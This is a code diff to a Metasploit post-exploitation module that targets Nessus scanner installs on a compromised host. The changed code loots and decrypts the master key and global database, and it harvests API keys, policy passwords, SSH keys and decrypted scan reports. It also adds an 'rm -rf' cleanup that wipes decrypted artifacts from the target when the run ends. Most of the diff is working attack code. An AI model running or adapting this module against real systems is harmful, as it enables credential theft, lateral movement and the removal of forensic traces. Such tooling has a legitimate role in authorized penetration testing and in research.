@@ -87,7 +87,10 @@ class MetasploitModule < Msf::Post
           most recently modified source reports. IMPORT_SCANS (default
           false) then db_imports them into the Metasploit workspace
           (hosts/ports/vulns; credentials are always reported via the
-          creds tables regardless).
+          creds tables regardless). Every decrypted artifact the
+          extractor stages on the target lives in one temp directory
+          that the module wipes when the run finishes, however many
+          reports DUMP_SCANS pulled.
 
           REST API keys at rest are MD5(salt_hex + secret_hex) in the
           UserApiKeys table (accessKey plaintext, secretKey hashed), so
@@ -132,7 +135,7 @@ class MetasploitModule < Msf::Post
       OptString.new('NESSUS_DIR', [false, 'Nessus install root (auto-detect if blank)', '']),
       OptBool.new('GET_DB', [true, 'Loot global.db (+wal/shm) for offline cracking', true]),
       OptBool.new('DECRYPT_DB', [true, 'After looting master.key + global.db: decrypt them locally (offline chain) and harvest UserApiKeys, policy credentials and users from the plaintext database', true]),
-      OptInt.new('DUMP_SCANS', [true, 'Pull decrypted scans back as .nessus XML (ALL action): -1 = all (default), 0 = none, N = the N most recently modified source reports', -1]),
+      OptInt.new('DUMP_SCANS', [true, 'Pull decrypted scans back as .nessus XML (ALL action): -1 = all (default), 0 = none, N = the N most recently modified source reports. Decrypted temp copies (unselected reports included) are wiped from the target when the run finishes', -1]),
       OptBool.new('IMPORT_SCANS', [true, 'db_import the dumped .nessus files into the Metasploit workspace', false]),
     ]
     register_advanced_options [
@@ -153,18 +156,33 @@ class MetasploitModule < Msf::Post
     end
     print_scanner_info
 
-    case action.name
-    when 'FILES'
-      run_files
-      run_decrypt_db if datastore['DECRYPT_DB']
-    when 'MEMORY'
-      run_memory
-    else
-      run_files
-      run_memory
-      run_decrypt_db if datastore['DECRYPT_DB']
-      run_report_pull if datastore['DUMP_SCANS'] != 0
+    begin
+      case action.name
+      when 'FILES'
+        run_files
+        run_decrypt_db if datastore['DECRYPT_DB']
+      when 'MEMORY'
+        run_memory
+      else
+        run_files
+        run_memory
+        run_decrypt_db if datastore['DECRYPT_DB']
+        run_report_pull if datastore['DUMP_SCANS'] != 0
+      end
+    ensure
+      cleanup_target_tmp
     end
+  end
+
+  # the extractor stages decrypted artifacts (plaintext global.db, report
+  # databases, XML exports) in a target temp dir; wipe it once every lane
+  # that might read it is done, whatever happened above
+  def cleanup_target_tmp
+    return if @db_tmp_dir.to_s.empty?
+
+    vprint_status("Removing decrypted artifacts staged in #{@db_tmp_dir}")
+    cmd_exec("rm -rf #{@db_tmp_dir}")
+    @db_tmp_dir = nil
   end
 
   ##
@@ -375,9 +393,10 @@ class MetasploitModule < Msf::Post
   ##
   # report XML pull lane: the extractor already decrypted every on-disk
   # report and emitted .nessus XML beside each (temp dir on the target);
-  # pull those back as loot, optionally db_import them, then clean up.
-  # DUMP_SCANS selects how many: -1 all, N the N most recently modified
-  # source reports, 0 skips the lane entirely.
+  # pull those back as loot and optionally db_import them. The temp dir,
+  # unselected reports included, is wiped by cleanup_target_tmp when the
+  # run finishes. DUMP_SCANS selects how many: -1 all, N the N most
+  # recently modified source reports, 0 skips the lane entirely.
   ##
 
   def run_report_pull
@@ -404,12 +423,7 @@ class MetasploitModule < Msf::Post
                         data, name, "Nessus scan XML (decrypted from #{e['report']})")
       print_good("#{name} -> #{loot} (#{scan_xml_summary(data)})")
       loot_paths << loot
-      rm_f(e['path'])
-      rm_f(e['path'].sub(/\.nessus$/, '.sqlite'))
     end
-    # tidy the temp dir if we emptied it
-    dirs = selected.map { |e| File.dirname(e['path']) }.uniq
-    dirs.each { |d| cmd_exec("rmdir #{d} 2>/dev/null") }
     print_status("Pulled #{loot_paths.length} .nessus XML files as loot")
 
     import_nessus_files(loot_paths) if datastore['IMPORT_SCANS'] && !loot_paths.empty?
@@ -487,8 +501,7 @@ class MetasploitModule < Msf::Post
   end
 
   def loot_file(id, path, ctype, desc, tbl)
-    # generous timeout: shells on slow links stall well past the cmd_exec default
-    data = cmd_exec("cat #{path}", nil, 120)
+    data = read_file_b64(path)
     return if data.nil? || data.empty?
 
     loot_path = store_loot("nessus.#{id}", ctype, session, data, File.basename(path), "Nessus #{desc}")
@@ -573,7 +586,16 @@ class MetasploitModule < Msf::Post
     end
     @reports_decrypted = true unless (db['reports_decrypted'] || []).empty?
     @report_xml = db['report_xml'] || []
+    @db_tmp_dir = db['tmp_dir'] if db['tmp_dir']
     (db['creds'] || []).each do |row|
+      # key-based policy credentials report as SSH keys, never as
+      # blank-password credentials
+      unless row['ssh_key'].to_s.empty?
+        report['ssh_keys'] ||= []
+        report['ssh_keys'] << row['ssh_key'] unless report['ssh_keys'].include?(row['ssh_key'])
+      end
+      next if row['password'].to_s.empty?
+
       report['creds'] ||= []
       unless report['creds'].any? { |r| r['service'] == row['service'] && r['username'] == row['username'] && r['password'] == row['password'] }
         report['creds'] << row
@@ -696,7 +718,7 @@ class MetasploitModule < Msf::Post
     # the API answers on the scanner's own HTTPS port; the pair authenticates
     # as the key's owning user (X-ApiKeys header)
     service_data = {
-      address: ::Rex::Socket.getaddress(session.sock.peerhost, true),
+      address: ::Rex::Socket.getaddress(rhost || session.session_host, true),
       port: 8834,
       service_name: 'nessus-api',
       protocol: 'tcp',
